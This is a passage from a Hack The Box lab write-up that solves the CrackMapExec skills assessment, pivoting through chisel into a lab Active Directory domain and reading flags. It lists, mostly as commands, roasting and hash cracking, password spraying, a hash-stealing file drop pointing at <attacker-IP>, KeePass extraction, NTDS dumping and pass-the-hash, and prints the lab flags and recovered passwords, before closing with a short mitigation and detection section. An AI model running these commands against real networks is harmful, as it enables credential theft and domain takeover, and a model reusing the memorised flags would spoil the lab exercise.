+
+Let’s start with the proxychains.conf file:
+
+```
+1
+sudo nano /etc/proxychains.conf
+```
+
+just as with ‘Proxychains with CME’ – we add in the file the proxy ‘socks 5
+127.0.0.1 1080’
+
+Now to the chisel – now we need the chisel client only. We will download chisel
+client for Linux (and64)
+
+```
+1
+wget
+```
+
+`https://github.com/jpillora/chisel/releases/download/v1.7.7/`
+chisel_1.7.7_linux_amd64.gz -O chisel.gz -q;
+
+gunzip -d chisel.gz;
+
+```
+1
+chmod +x chisel;
+```
+
+```
+1
+./chisel client <target-IP>:1080 socks;
+```
+
+[img: Figure 66.1 — Lab execution and output verification (Page 66)]
+Figure 66.1 — Lab execution and output verification (Page 66)
+
+[img: Figure 67.1 — Lab execution and output verification (Page 67)]
+Figure 67.1 — Lab execution and output verification (Page 67)
+
+[img: Figure 67.2 — Lab execution and output verification (Page 67)]
+Figure 67.2 — Lab execution and output verification (Page 67)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u '' -p ''
+--rid-brute 10000
+```
+
+*we make sure to set the –rid-brute to brute force NOT the default first 4000
+options, but to a value large enough to cover all the options. 10000 should
+suffice. *
+
+*
+*
+
+We can observe that there are roughly 5603 users  (according to highest ID, I
+didn’t made exact count). Let’s keep those users in a file:
+
+[img: Figure 68.1 — Lab execution and output verification (Page 68)]
+Figure 68.1 — Lab execution and output verification (Page 68)
+
+[img: Figure 68.2 — Lab execution and output verification (Page 68)]
+Figure 68.2 — Lab execution and output verification (Page 68)
+
+[img: Figure 68.3 — Lab execution and output verification (Page 68)]
+Figure 68.3 — Lab execution and output verification (Page 68)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+2
+sudo proxychains -q crackmapexec ldap 172.16.15.3 -u
+userslist.txt -p '' -d dc01.inlanefreight.local --asreproast asreproast.out | grep '\$'
+```
+
+We have a hash, it belongs to ‘Juliette’! Let’s crack it just as we did in ‘Finding
+ASREPRoastable Accounts’ section.
+We use the password list ‘rockyou.txt’.
+And We will use the hashcat -m value of 18200 for ‘as-rep’ hash, we will crack
+the hashed using the command:
+
+```
+1
+hashcat -m 18200 asreproast.out rockyou.txt
+```
+
+[img: Figure 69.1 — Lab execution and output verification (Page 69)]
+Figure 69.1 — Lab execution and output verification (Page 69)
+
+[img: Figure 69.2 — Lab execution and output verification (Page 69)]
+Figure 69.2 — Lab execution and output verification (Page 69)
+
+Lab Question (Page 70): Gain access to the SQL01 and submit the contents of the flag located in C:\Users\Public\flag.txt.
+
+Flag / Answer: `R3Us3_D4t@_Fr0m_DB`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s start with initiating a kerberoastable accounts search as we did in
+‘Finding Kerberoastable Accounts’ section, using Juliette user.
+*note – the process about to be shown will not work without the credentials,
+so it would not had work in the first question. *
+
+As we did in ‘Finding Kerberoastable Accounts’ section – we will first set the
+‘/etc/hosts’ link between the dc01.inlanefreight.local domain and the dc01 IP
+172.16.15.3:
+
+```
+1
+sudo nano /etc/hosts
+```
+
+and in it:
+
+[img: Figure 70.1 — Lab execution and output verification (Page 70)]
+Figure 70.1 — Lab execution and output verification (Page 70)
+
+[img: Figure 70.2 — Lab execution and output verification (Page 70)]
+Figure 70.2 — Lab execution and output verification (Page 70)
+
+172.16.15.3 dc01.inlanefreight.local inlanefreight.local
+
+Now the host and IP are linked.
+
+Now let’s proceed with the kerberoatable accounts discovery:
+
+```
+1
+sudo proxychains -q crackmapexec ldap
+```
+
+dc01.inlanefreight.local -u Juliette -p Password1 –
+kerberoasting kerberoasting.out
+
+We found a krbtgs hash of ‘Atul’ - It was outputted to ‘kerberoasting.out’. Let’s
+crack it (with rockyou):
+
+```
+1
+hashcat -m 13100 kerberoasting.out rockyou.txt
+```
+
+*
+*
+
+[img: Figure 71.1 — Lab execution and output verification (Page 71)]
+Figure 71.1 — Lab execution and output verification (Page 71)
+
+[img: Figure 71.2 — Lab execution and output verification (Page 71)]
+Figure 71.2 — Lab execution and output verification (Page 71)
+
+[img: Figure 71.3 — Lab execution and output verification (Page 71)]
+Figure 71.3 — Lab execution and output verification (Page 71)
+
+The password is ‘hooters1’ – meaning the credentials are ‘Atul:hooters1’.
+
+Let’s proceed in doing a share listing with ‘Atul’:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u Atul -p
+hooters1 --shares
+```
+
+‘Atul’ has read permissions to the share ‘DEV’ (which ‘Juliette’ doesn’t).
+
+Let’s take a look in it – searching for txt files:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u Atul -p
+hooters1 --spider DEV --pattern txt
+```
+
+We take immediate notice in ‘sql_dev_creds.txt’ – let’s download the file to our
+pwnbox, and read it:
+
+[img: Figure 72.1 — Lab execution and output verification (Page 72)]
+Figure 72.1 — Lab execution and output verification (Page 72)
+
+[img: Figure 72.2 — Lab execution and output verification (Page 72)]
+Figure 72.2 — Lab execution and output verification (Page 72)
+
+[img: Figure 72.3 — Lab execution and output verification (Page 72)]
+Figure 72.3 — Lab execution and output verification (Page 72)
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u Atul -p
+hooters1 --share DEV --get-file sql_dev_creds.txt sql_dev_creds.txt;
+```
+
+```
+1
+cat sql_dev_creds.txt;
+```
+
+We get the credentials ‘sqldev:Sq!D3vUs3R’ (ignore those ‘??’ characters-
+things).
+
+Let’s use the credentials on ‘SQL01’ (172.16.15.15) to mssql escalate our
+privileges, as we did in ‘MSSQL Enumeration and Attacks’, and then get the flag.
+We will use the local-auth authentication as the credentials are not domain-
+based.
+*note – the following mssql privilege escalation will not work for either
+‘Juliette’ or ‘Atul’. *
+
+```
+1
+2
+3
+sudo proxychains -q crackmapexec mssql 172.16.15.15 -u
+'sqldev' -p 'Sq!D3vUs3R' -M mssql_priv -o ACTION=privesc --
+local-auth
+```
+
+‘sqldev’ can impersonate ‘netdb’.
+
+Now we can run commands on the ‘SQL01’ host. Let’s take the flag:
+
+```
+1
+2
+3
+sudo proxychains -q crackmapexec mssql 172.16.15.15 -u
+'sqldev' -p 'Sq!D3vUs3R' -x 'type C:\Users\Public\flag.txt'
+--local-auth
+```
+
+[img: Figure 73.1 — Lab execution and output verification (Page 73)]
+Figure 73.1 — Lab execution and output verification (Page 73)
+
+[img: Figure 73.2 — Lab execution and output verification (Page 73)]
+Figure 73.2 — Lab execution and output verification (Page 73)
+
+Lab Question (Page 74): Gain access to the DEV01 and submit the contents of the flag located in C:\Users\Administrator\Desktop\flag.txt.
+
+Flag / Answer: `W3_F1nD_Cr3d$_EverY_Wh3re`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s use ‘sqldev’ to take a look at ‘SQL01’ database, we will begin with
+enumerating the databases in that host:
+
+```
+1
+2
+3
+sudo proxychains -q crackmapexec mssql 172.16.15.15 -u
+'sqldev' -p 'Sq!D3vUs3R' -q "SELECT name FROM
+master.dbo.sysdatabases" --local-auth
+```
+
+We have this ‘interns’ database. Let’s see what tables are in it:
+
+```
+1
+2
+3
+sudo proxychains -q crackmapexec mssql 172.16.15.15 -u
+'sqldev' -p 'Sq!D3vUs3R' -q "SELECT table_name from
+interns.INFORMATION_SCHEMA.TABLES" --local-auth
+```
+
+‘interns’ database has a table ‘details’. Let’s read everything in this table:
+
+```
+1
+2
+3
+sudo proxychains -q crackmapexec mssql 172.16.15.15 -u
+'sqldev' -p 'Sq!D3vUs3R' -q "SELECT * from
+[interns].[dbo].details" --local-auth
+```
+
+[img: Figure 74.1 — Lab execution and output verification (Page 74)]
+Figure 74.1 — Lab execution and output verification (Page 74)
+
+[img: Figure 74.2 — Lab execution and output verification (Page 74)]
+Figure 74.2 — Lab execution and output verification (Page 74)
+
+[img: Figure 74.3 — Lab execution and output verification (Page 74)]
+Figure 74.3 — Lab execution and output verification (Page 74)
+
+*
+*
+
+The table contains credentials of the users ‘intern1’ to ‘intern33’, and the
+password to them all is ‘Welcome1’.
+
+Let’s use the following bash script to create a txt file called ‘interns.txt’ that
+contains all of those interns:
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+#!/bin/bash
+
+output_file="interns.txt"
+
+for i in {1..33}; do
+    echo "intern${i}" >> "$output_file"
+done
+
+# Confirm the file has been created
+echo "interns written to $output_file"
+```
+
+we call it ‘interns.sh’:
+
+[img: Figure 75.1 — Lab execution and output verification (Page 75)]
+Figure 75.1 — Lab execution and output verification (Page 75)
+
+[img: Figure 75.2 — Lab execution and output verification (Page 75)]
+Figure 75.2 — Lab execution and output verification (Page 75)
+
+[img: Figure 75.3 — Lab execution and output verification (Page 75)]
+Figure 75.3 — Lab execution and output verification (Page 75)
+
+Let’s give it execution permissions, and run it:
+
+```
+1
+2
+chmod u+x interns.sh;
+./interns.sh;
+```
+
+Let’s check the output file ‘interns.txt’:
+
+*
+*
+
+Great we have the interns file ready, now let’s bruteforce ‘DC01’ to see what
+intern is a valid user in this host, using ‘password spray’ technique with the
+password ‘Welcome1’:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u
+interns.txt -p Welcome1 | grep '[+]'
+```
+
+‘intern30’ is a valid user of ‘DC01’.
+
+Let’s see what shares ‘intern30’ can access in ‘DC01’:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u intern30
+-p Welcome1 --shares
+```
+
+[img: Figure 76.1 — Lab execution and output verification (Page 76)]
+Figure 76.1 — Lab execution and output verification (Page 76)
+
+[img: Figure 76.2 — Lab execution and output verification (Page 76)]
+Figure 76.2 — Lab execution and output verification (Page 76)
+
+[img: Figure 76.3 — Lab execution and output verification (Page 76)]
+Figure 76.3 — Lab execution and output verification (Page 76)
+
+[img: Figure 76.4 — Lab execution and output verification (Page 76)]
+Figure 76.4 — Lab execution and output verification (Page 76)
+
+‘intern30’ as writing access to ‘DEV_INTERN’.
+We can use the hash stealing technique we used in ‘Stealing Hashes’ section -
+meaning to plant an ‘agent’, a special file that upon trigger by a user, it sends
+NTLM that can be intercepted.
+
+Now, we would want to use the ‘LNK’ method we did in ‘Stealing Hashes’,
+however going back to the content intercepted in ‘DEV’ share by ‘Atul’ – we
+also have ‘note.txt’:
+
+Upon download and read the note:
+
+‘LNK’ option is blocked, we have to use another method.
+
+For that we will use the ‘drop-sc Module’ technique, also covered in ‘Stealing
+Hashes’ section. We will state initiating a responder listener:
+
+```
+1
+sudo responder -I tun0
+```
+
+[img: Figure 77.1 — Lab execution and output verification (Page 77)]
+Figure 77.1 — Lab execution and output verification (Page 77)
+
+[img: Figure 77.2 — Lab execution and output verification (Page 77)]
+Figure 77.2 — Lab execution and output verification (Page 77)
+
+[img: Figure 77.3 — Lab execution and output verification (Page 77)]
+Figure 77.3 — Lab execution and output verification (Page 77)
+
+*
+*
+
+Now as the responder is listening, let’s drop the ‘agent’ – ‘searchConnector-ms’
+file:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u intern30
+-p Welcome1 -M drop-sc -o URL=\\\\<attacker-IP>\\secret SHARE=DEV_INTERN FILENAME=secret
+```
+
+[img: Figure 78.1 — Lab execution and output verification (Page 78)]
+Figure 78.1 — Lab execution and output verification (Page 78)
+
+[img: Figure 78.2 — Lab execution and output verification (Page 78)]
+Figure 78.2 — Lab execution and output verification (Page 78)
+
+[img: Figure 78.3 — Lab execution and output verification (Page 78)]
+Figure 78.3 — Lab execution and output verification (Page 78)
+
+[img: Figure 78.4 — Lab execution and output verification (Page 78)]
+Figure 78.4 — Lab execution and output verification (Page 78)
+
+It says a ‘searchConnector-ms’ file ‘secret’ was created. Let’s check the
+
+```
+1
+responder:
+```
+
+We’ve got a hash! Which belongs to ‘james’. The hash is NTLMv2 hash, so we
+will intercept it with hashcat -m 5600, and ‘rockyou.txt’ wordlist:
+
+```
+1
+hashcat -m 5600 hash.txt rockyou.txt
+```
+
+*
+*
+
+The password is ‘04apple’.
+
+We’ve obtained new credentials: ‘james:04apple’.
+With james’s credentials – we can check for GMSA – ‘Group Managed Service
+Account’. Let’s check for those in ‘DC01’:
+
+```
+1
+sudo proxychains -q crackmapexec ldap 172.16.15.3 -u james -p 04apple --gmsa
+```
+
+[img: Figure 79.1 — Lab execution and output verification (Page 79)]
+Figure 79.1 — Lab execution and output verification (Page 79)
+
+[img: Figure 79.2 — Lab execution and output verification (Page 79)]
+Figure 79.2 — Lab execution and output verification (Page 79)
+
+[img: Figure 79.3 — Lab execution and output verification (Page 79)]
+Figure 79.3 — Lab execution and output verification (Page 79)
+
+[img: Figure 79.4 — Lab execution and output verification (Page 79)]
+Figure 79.4 — Lab execution and output verification (Page 79)
+
+Lab Question (Page 80): Read the flag from the shared folder Ccache.
+
+Flag / Answer: `Non_D0m41n_@dM1ns_H@s_Privs`
+
+#### Technical Methodology & Exploit Execution:
+
+using ‘svc_devadm$’ user – let’s run shares enumeration to ‘DEV01’ to
+see to what shares the user has access to:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.20 -u
+svc_devadm$ -H 02f9f62c9512a096d9d0873a203fa0a4 --shares
+```
+
+‘svc_devadm$’ has READ and WRITE access to both ‘C$’ and ‘Admin$’ shares.
+
+Let’s use the ‘spidering’ technique to look into the ‘C$’ share for some txt files,
+see what we can find:
+
+[img: Figure 80.1 — Lab execution and output verification (Page 80)]
+Figure 80.1 — Lab execution and output verification (Page 80)
+
+[img: Figure 80.2 — Lab execution and output verification (Page 80)]
+Figure 80.2 — Lab execution and output verification (Page 80)
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.20 -u
+svc_devadm$ -H '02f9f62c9512a096d9d0873a203fa0a4' --spider C$ --pattern txt
+```
+
+There seems to be the presence of ‘KeePass’ in the host.
+
+Let’s see what we can find in there using the ‘keepass_discover’ module:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.20 -u
+svc_devadm$ -H '02f9f62c9512a096d9d0873a203fa0a4' -M
+```
+
+keepass_discover
+
+We’ve found ‘Roaming\KeePass\KeePass.config.xml’ file
+
+Let’s extract whatever data we can from it:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.20 -u
+svc_devadm$ -H '02f9f62c9512a096d9d0873a203fa0a4' -M keepass_trigger -o ACTION=ADD KEEPASS_CONFIG_PATH=C:/Users/Administrator/AppData/Roaming/K eePass/KeePass.config.xml
+```
+
+*remember – the path is with forward slash (‘/’). *
+
+[img: Figure 81.1 — Lab execution and output verification (Page 81)]
+Figure 81.1 — Lab execution and output verification (Page 81)
+
+[img: Figure 81.2 — Lab execution and output verification (Page 81)]
+Figure 81.2 — Lab execution and output verification (Page 81)
+
+→
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.20 -u
+svc_devadm$ -H '02f9f62c9512a096d9d0873a203fa0a4' -M keepass_trigger -o ACTION=POLL
+```
+
+The extracted data was downloaded to our attacking pwnbox in
+‘/tmp/export.xml’.
+
+Let’s open the downloaded ‘/tmp/export.xml’ file, filtering for the key-word
+‘password’:
+
+```
+1
+cat /tmp/export.xml | grep Password -B 1 -A 1 -i
+```
+
+*for every occurrence of the key-word ‘Password’ – we print the line itself, the
+line below it and the line above it. *
+
+There is a password ‘ASU934as0-dm23asd!’, but to whom it belongs?
+
+[img: Figure 82.1 — Lab execution and output verification (Page 82)]
+Figure 82.1 — Lab execution and output verification (Page 82)
+
+[img: Figure 82.2 — Lab execution and output verification (Page 82)]
+Figure 82.2 — Lab execution and output verification (Page 82)
+
+[img: Figure 82.3 — Lab execution and output verification (Page 82)]
+Figure 82.3 — Lab execution and output verification (Page 82)
+
+We will have to find the user to whom the password belongs with password
+spraying. We will be using the ‘userslist.txt’ created back in the first question.
+
+*if needed, in addition to the original method, the wordlist can also be
+generated with the command
+
+```
+1
+2
+3
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u james -p
+04apple --users | tail -n +5 | awk '{print $5}' >
+userslist.txt
+```
+
+using the fact ‘james’ has access to the ‘–users’ list in ‘DC01’.
+It is actually more recommended as it produces far less usernames than the ‘–
+rid-brute’. However, both methods will work*
+
+Let’s spray:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u
+userslist.txt -p 'ASU934as0-dm23asd!' | grep '[+]'
+```
+
+We’ve found a user – ‘nick’.
+We have now the credentials ‘nick:ASU934as0-dm23asd!’. Let’s see to what
+shares he can access in ‘DC01’:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
+'ASU934as0-dm23asd!' --shares
+```
+
+[img: Figure 83.1 — Lab execution and output verification (Page 83)]
+Figure 83.1 — Lab execution and output verification (Page 83)
+
+[img: Figure 83.2 — Lab execution and output verification (Page 83)]
+Figure 83.2 — Lab execution and output verification (Page 83)
+
+‘nick’ has READ and WRITE permissions to ‘Ccashe’ share. Let’s look for a flag in
+there:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
+'ASU934as0-dm23asd!' --spider Ccache --pattern flag
+```
+
+Here is the flag, right in the share. Let’s download it:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
+'ASU934as0-dm23asd!' --share Ccache --get-file flag.txt
+```
+
+flag.txt
+
+And read it:
+
+[img: Figure 84.1 — Lab execution and output verification (Page 84)]
+Figure 84.1 — Lab execution and output verification (Page 84)
+
+[img: Figure 84.2 — Lab execution and output verification (Page 84)]
+Figure 84.2 — Lab execution and output verification (Page 84)
+
+[img: Figure 84.3 — Lab execution and output verification (Page 84)]
+Figure 84.3 — Lab execution and output verification (Page 84)
+
+Lab Question (Page 85): Gain access to the DC01 and submit the contents of the flag located in C:\Users\Administrator\Desktop\flag.txt.
+
+Flag / Answer: `CME_R00cK$`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s begin by take a look once again to the ‘Cache’ share using ‘nick’
+user. maybe there is some Kerberos ticket lying in there:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
+'ASU934as0-dm23asd!' --spider Ccache --pattern ccache
+```
+
+There is a ticket, belonging to the service user ‘svc_inlaneadm’.
+Let’s download it, and load it to our environment variable ‘KRB5CCNAME’ so we
+can use ‘svc_inlaneadm’ account:
+
+```
+1
+2
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
+'ASU934as0-dm23asd!' --share Ccache --get-file
+```
+
+svc_inlaneadm@INLANEFREIGHT.LOCAL_krbtgt~INLANEFREIGHT.LOCAL
+@INLANEFREIGHT.LOCAL.ccaches
+svc_inlaneadm@INLANEFREIGHT.LOCAL_krbtgt~INLANEFREIGHT.LOCAL
+@INLANEFREIGHT.LOCAL.ccaches
+
+File downloaded to our attacking pwnbox. Let’s put it in our environment
+variable ‘KRB5CCNAME’:
+
+```
+1
+export KRB5CCNAME=svc_inlaneadm@INLANEFREIGHT.LOCAL_krbtgt~INLANEFR
+```
+
+EIGHT.LOCAL@INLANEFREIGHT.LOCAL.ccaches
+
+[img: Figure 85.1 — Lab execution and output verification (Page 85)]
+Figure 85.1 — Lab execution and output verification (Page 85)
+
+[img: Figure 85.2 — Lab execution and output verification (Page 85)]
+Figure 85.2 — Lab execution and output verification (Page 85)
+
+Now we should be able to run operating using ‘svc_inlaneadm’ with Kerberos
+authentication.
+
+We can use ‘svc_inlaneadm’ to dump the ntds content, and get the NTLM
+hashes of the various users of the domain, including the Administrator:
+
+```
+1
+sudo proxychains -q crackmapexec smb 172.16.15.3 --use-kcache --ntds
+```
+
+The marked part is the NTLM hash of the administrator –
+‘935f8a2f4fc9ec7b45c54a1044c74c08’.
+
+*we can also dump a specific for ‘Administrator’:
+
+```
+1
+sudo proxychains -q crackmapexec smb 172.16.15.3 --use-kcache --ntds --user 'Administrator'
+```
+
+*
+
+[img: Figure 86.1 — Lab execution and output verification (Page 86)]
+Figure 86.1 — Lab execution and output verification (Page 86)
+
+[img: Figure 86.2 — Lab execution and output verification (Page 86)]
+Figure 86.2 — Lab execution and output verification (Page 86)
+
+[img: Figure 86.3 — Lab execution and output verification (Page 86)]
+Figure 86.3 — Lab execution and output verification (Page 86)
+
+Let’s use pass the hash on the Administrator user to obtain the flag, using smb
+command execution:
+
+```
+1
+2
+3
+sudo proxychains -q crackmapexec smb 172.16.15.3 -u
+Administrator -H '935f8a2f4fc9ec7b45c54a1044c74c08' -x 'type
+C:\Users\Administrator\Desktop\flag.txt'
+```
+
+*we can also use ‘-X’ to execute powershell commands as well. Which can also
+be used to obtain the flag *
+
+[img: Figure 87.1 — Lab execution and output verification (Page 87)]
+Figure 87.1 — Lab execution and output verification (Page 87)
+
+## Enterprise Defense & Mitigation Blueprint
+
+To neutralize the attack vectors demonstrated throughout this module, security engineers and infrastructure administrators should implement layered defense-in-depth controls:
+
+- Principle of Least Privilege (PoLP): Strictly segregate administrative rights, isolate service accounts into managed domains (gMSAs), and strip unnecessary capabilities (`CAP_SETUID`, `SeImpersonatePrivilege`).
+
+- Input Validation & Parameterization: Neutralize command injection, LFI, and parameter tampering at the source by utilizing strict type allowlists, parameterized ORMs, and secure input sanitization.
+
+- Network Boundary Segmentation: Isolate sensitive internal management ports (SSH, WinRM, SMB, RDP, SQL) behind bastion hosts and multi-factor VPN gateways with network-level microsegmentation.
+
+- Telemetry & Threat Detection: Forward audit logs (Sysmon, Windows Event Logs, Linux Auditd, Zeek) to a centralized SIEM with behavioral rules targeting anomalous process spawning (`cmd.exe` from `w3wp.exe`, unexpected SUID execution, or mass port probing).
+
+## MITRE ATT&CK Mapping & Threat Matrix
+
+| Security Domain | Mapping Specification |
+
+| Primary Tactic | Enterprise Penetration Testing & Adversary Simulation |
+
+| Mitre Techniques | T1021.002, T1078, T1003 |
+
+| Common Weakness Enumerations | CWE-287, CWE-269 |
+
+### Adversary Tradecraft & Technique Breakdown
+
+| Technique ID | Technique Name | Tactic | Applied Offensive / Defensive Context |
+
+| T1021.002 | Remote Services: SMB/Windows Admin Shares | Lateral Movement | Executing commands across hosts via SMB |
+
+| T1078 | Valid Accounts | Initial Access / Persistence | Testing credentials across broad network ranges (Password Spraying) |
+
+| T1003 | OS Credential Dumping | Credential Access | Dumping LSA secrets, SAM, and NTDS.dit hashes via CME |
+
+### Identified Common Weakness Enumerations (CWE)
+
+- [CWE-287 : Improper Authentication](https://cwe.mitre.org/data/definitions/287.html)
+
+- [CWE-269 : Improper Privilege Management in Windows Environments](https://cwe.mitre.org/data/definitions/269.html)
+
+## Detection Engineering & Defensive Countermeasures
+
+Modern enterprise security programs must implement proactive, layered defense-in-depth controls to detect and mitigate the techniques covered in this module:
+
+- Windows Event ID 4624 (Type 3 network logon) occurring in rapid succession across multiple workstations from a single source IP.
+
+- Deploy SMB signing requirements across all workstations and servers to block relay attacks.
+
+- Disable Local Administrator account re-use across workstations (deploy Microsoft LAPS).
+
+## Authoritative References & Recommended Reading
+
+- [HTB Academy: Using CrackMapExec](https://academy.hackthebox.com/module/98) — Official Hack The Box curriculum track
+
+- [NetExec (Next Generation CrackMapExec) Documentation](https://www.netexec.wiki/) — Modern fork and documentation of CME capabilities
+
+- [Impacket Library Repository](https://github.com/fortra/impacket) — Underlying Python library powering network protocols
+
+- [Microsoft LAPS Deployment Guide](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-overview) — Local Administrator Password Solution
+
+ Fast Lab Solutions & Flags Summary Cheatsheet Component 
+
+Exercise Summary
+
+### Questions & Targets Summary
+
+        Quick reference table of questions, target commands, and checkpoints covered in this module.
+      
+
+0 Questions
+
+| Page / # | Lab Question | Flag / Answer | Walkthrough |
+
+ Bottom Series Next/Previous Controls 
+
+← Previous in series HTB Labs: Part 33 - Using the Metasploit Framework - Full Solutions
+Next in series → HTB Labs: Part 35 - Stack-Based Buffer Overflows on Linux x86 - Full Solutions
